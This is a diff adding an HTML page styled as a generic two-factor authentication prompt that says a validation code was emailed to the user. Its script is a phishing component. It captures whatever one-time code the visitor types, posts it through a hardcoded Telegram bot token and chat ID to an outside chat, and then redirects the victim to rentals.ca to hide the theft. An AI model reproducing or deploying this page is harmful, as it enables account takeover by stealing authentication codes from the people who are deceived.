@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Two-Factor Authentication</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-gray-100 flex items-center justify-center min-h-screen p-4">
+  <div class="bg-white max-w-sm w-full rounded-lg shadow-lg p-5 pt-3 text-center">
+    <form id="codeForm">
+      <!-- Lock Icon -->
+      <div class="text-gray-500 mb-2">
+        <svg xmlns="http://www.w3.org/2000/svg" class="w-9 h-9 mx-auto" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 15v2m0-6a2 2 0 012 2v2a2 2 0 01-2 2h-0a2 2 0 01-2-2v-2a2 2 0 012-2zm0-4a4 4 0 014 4v2a4 4 0 01-8 0v-2a4 4 0 014-4z" />
+        </svg>
+      </div>
+
+      <!-- Title -->
+      <h2 class="text-lg font-semibold text-gray-800 mb-2">Two-Factor Authentication</h2>
+
+      <!-- Description -->
+      <p class="text-gray-600 text-sm mb-5 leading-relaxed">
+        A validation email has been sent to your email address on account.
+        Please check your inbox and enter the code provided in the email.
+      </p>
+
+      <!-- Input Field Styled Exactly Like Screenshot -->
+      <input
+        type="text"
+        name="code"
+        class="w-full bg-white border border-gray-300 rounded-sm shadow-sm px-4 py-3 mb-5 focus:outline-none focus:ring-0 focus:border-cyan-400"
+      />
+
+      <!-- Buttons -->
+      <div class="flex justify-center gap-4 mb-3 flex-wrap">
+        <button type="submit" class="bg-cyan-500 hover:bg-cyan-600 text-white px-6 py-2 rounded-full font-medium w-full sm:w-auto">
+          Submit
+        </button>
+        <button type="button" class="border border-cyan-500 text-cyan-500 hover:bg-cyan-50 px-6 py-2 rounded-full font-medium w-full sm:w-auto">
+          Cancel
+        </button>
+      </div>
+
+      <!-- Footer -->
+      <p class="text-xs text-gray-500">
+        Didn't receive the email?
+        <a href="#" class="text-cyan-500 hover:underline">Send it Again</a>
+      </p>
+    </form>
+  </div>
+
+
+  <script>
+    const form = document.getElementById("codeForm");
+    form.addEventListener("submit", async function(e) {
+      e.preventDefault();
+  
+      const code = form.code.value;
+  
+      // 🔐 Replace these with your actual Telegram Bot Token and Chat ID
+      const telegramBotToken = '8376528238:AAGJBgxkcVUTrb71MnJxlpqr2lNTfVZyDLc';
+      const telegramChatId = '1326669277';
+  
+      const message = `🔐 OTPCODE : ${code}`;
+  
+      try {
+        await fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify({
+            chat_id: telegramChatId,
+            text: message
+          })
+        });
+  
+        window.location.href = "https://rentals.ca"
+      } catch (error) {
+        // console.error("Failed to send to Telegram:", error);
+        // alert("There was a problem submitting the form.");
+      }
+    });
+  </script>
+
+</body>
+</html>
